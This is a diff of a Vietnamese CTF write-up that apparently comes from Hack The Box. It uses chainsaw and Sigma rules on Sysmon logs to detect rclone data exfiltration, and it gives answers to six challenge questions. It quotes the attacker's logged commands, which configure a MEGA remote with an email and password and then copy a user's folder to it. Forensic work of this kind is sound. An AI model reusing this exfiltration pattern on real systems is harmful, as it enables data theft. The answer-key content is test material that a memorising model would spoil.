@@ -14,14 +14,14 @@ tags:
 cover: "/images/covers/htb.jpg"
 ---
 
-### 1. Analysis
+## 1. Scenario
 * **Given:** một folder tên `Logs` và một folder tên `sigma_rules`
 * **Description:** Bạn và đồng sự của Pandora là Wade chịu trách nhiệm dẫn đầu cuộc điều tra tìm vị trí của cổ vật. Gần đây anh ấy phát hiện một số traffic bất thường phát ra từ máy mình, khiến anh nghi ngờ máy đã bị xâm nhập. Sau khi kiểm tra nhanh, nỗi lo đó đã thành sự thật. Giờ Pandora muốn xem liệu attacker có tạo ra traffic đáng ngờ đó trong giai đoạn exfiltration hay không. Pandora tin rằng kẻ tấn công đã dùng rclone để tuồn nghiên cứu của Wade lên cloud. Sử dụng công cụ "chainsaw" và các sigma rules được cung cấp, bạn có thể phát hiện việc sử dụng rclone từ event logs của Sysmon không? Để lấy flag, hãy kết nối tới dịch vụ docker và trả lời đúng toàn bộ câu hỏi.
 * **Hints:**   
     * Không có gợi ý
 
-### 2. Investigation
-#### POCHITA THE CHAINSAW DEVILLLL
+## 2. Investigation
+### POCHITA THE CHAINSAW DEVILLLL
 Theo thông tin từ đề bài, bài này hướng ta cài đặt công cụ tên là `chainsaw`. Bạn có thể tải `chainsaw` tại đây: [chainsaw](https://github.com/WithSecureLabs/chainsaw). Vì mình dùng `WSL` nên mình cài bản `chainsaw_aarch64-unknown-linux-gnu.tar.gz` cho bài này.
 
 Về cơ bản, chainsaw là một công cụ đọc `Windows Event Logs` rất mạnh. Nó săn tìm các hoạt động độc hại bằng cách đối chiếu các bản ghi log với bộ quy tắc phát hiện gọi là `Sigma` rules. Thông thường bạn sẽ cần tải bộ sigma rules từ [Sigma Rules](https://github.com/SigmaHQ/sigma). Nhưng bài này đã cho sẵn cả `sigma_rules` và `Logs` nên ta không cần tải thêm rule nào khác.
@@ -166,51 +166,75 @@ Câu lệnh Linux để chạy `chainsaw` có dạng như sau:
 
 [+] 2 Detections found on 2 documents
 ```
-* **Câu hỏi thứ nhất:** `What is the email of the attacker used for the exfiltration process? (for example: name@email.com)`
-    * Ở detection đầu tiên, ta thấy dòng command line:
+#### Task 1
+
+```text
+What is the email of the attacker used for the exfiltration process? (for example: name@email.com)
+```
+* Ở detection đầu tiên, ta thấy dòng command line:
 ```bash
 "C:\Users\wade\AppData\Local\Temp\rclone-v1.61-windows-amd64\rclone.exe" config create remote mega user majmeret@protonmail.com pass FBMeavdiaFZbWzpMqIVhJCGXZ5XXZI1qsU3EjhoKQw0rEoQqHyI
 ```
 
 * Vậy đáp án là: `majmeret@protonmail.com`
 
-* **Câu hỏi thứ hai:** `What is the password of the attacker used for the exfiltration process? (for example: password123)`
-    * Ta đã xác định được password ở câu trước.
+#### Task 2
+
+```text
+What is the password of the attacker used for the exfiltration process? (for example: password123)
+```
+* Ta đã xác định được password ở câu trước.
 
 * Vậy đáp án là: `FBMeavdiaFZbWzpMqIVhJCGXZ5XXZI1qsU3EjhoKQw0rEoQqHyI`
 
-* **Câu hỏi thứ ba:** `What is the Cloud storage provider used by the attacker? (for example: cloud)`
-    * Cấu trúc của lệnh `rclone config create` là:
-    ```bash
-    rclone config create <name> <type> ...
-    ``` 
-    * Trong command line phát hiện được, ta thấy cấu hình có tên là `remote`, còn nhà cung cấp lưu trữ là `mega`. Ngoài `mega`, rclone hỗ trợ hơn 40 loại cloud khác nhau như `drive`, `dropbox`, ... bạn có thể đọc thêm về `rclone` tại đây: [rclone](https://rclone.org/)
+#### Task 3
+
+```text
+What is the Cloud storage provider used by the attacker? (for example: cloud)
+```
+* Cấu trúc của lệnh `rclone config create` là:
+```bash
+rclone config create <name> <type> ...
+``` 
+* Trong command line phát hiện được, ta thấy cấu hình có tên là `remote`, còn nhà cung cấp lưu trữ là `mega`. Ngoài `mega`, rclone hỗ trợ hơn 40 loại cloud khác nhau như `drive`, `dropbox`, ... bạn có thể đọc thêm về `rclone` tại đây: [rclone](https://rclone.org/)
 * Vậy đáp án là: `mega`
 
-* **Câu hỏi thứ tư:** `What is the ID of the process used by the attackers to configure their tool? (for example: 1337)` 
-    * Nhìn lại detection đầu tiên (lệnh cấu hình), ta có thể lấy `PID` từ chi tiết log:
-    ```bash
-    ProcessId: 3820
-    ``` 
+#### Task 4
+
+```text
+What is the ID of the process used by the attackers to configure their tool? (for example: 1337)
+```
+* Nhìn lại detection đầu tiên (lệnh cấu hình), ta có thể lấy `PID` từ chi tiết log:
+```bash
+ProcessId: 3820
+``` 
 * Vậy đáp án là: `3820`
 
-* **Câu hỏi thứ năm:** `What is the name of the folder the attacker exfiltrated; provide the full path. (for example: C:\Users\user\folder)`
-    * Vì lệnh đầu là lệnh cấu hình, để trả lời câu này ta cần xem detection thứ hai, đây mới là lệnh exfiltrate dữ liệu thực sự:
-    ```bash
-    "C:\Users\wade\AppData\Local\Temp\rclone-v1.61.1-windows-amd64\rclone.exe" copy C:\Users\Wade\Desktop\Relic_location\ remote:exfiltration -v
-    ``` 
-    * Cấu trúc của lệnh là:
-    ```bash
-    rclone copy <file_copied> <config_name:file_to_copy>
-    ``` 
+#### Task 5
+
+```text
+What is the name of the folder the attacker exfiltrated; provide the full path. (for example: C:\Users\user\folder)
+```
+* Vì lệnh đầu là lệnh cấu hình, để trả lời câu này ta cần xem detection thứ hai, đây mới là lệnh exfiltrate dữ liệu thực sự:
+```bash
+"C:\Users\wade\AppData\Local\Temp\rclone-v1.61.1-windows-amd64\rclone.exe" copy C:\Users\Wade\Desktop\Relic_location\ remote:exfiltration -v
+``` 
+* Cấu trúc của lệnh là:
+```bash
+rclone copy <file_copied> <config_name:file_to_copy>
+``` 
 * Vậy đáp án là: `C:\Users\Wade\Desktop\Relic_location`
 
-* **Câu hỏi thứ sáu:** `What is the name of the folder the attacker exfiltrated the files to? (for example: exfil_folder)`
+#### Task 6
 
-    * Ta đã xác định được đáp án ở câu trước.
- 
+```text
+What is the name of the folder the attacker exfiltrated the files to? (for example: exfil_folder)
+```
+
+* Ta đã xác định được đáp án ở câu trước.
+
 * Vậy đáp án là: `exfiltration`
-  
+
 ```bash
 kittne@DESKTOP-C0H1UVN:/mnt/d/sv_it/htb/Easy/Easy/Packet Cyclone$ nc 154.57.164.69 30561
 
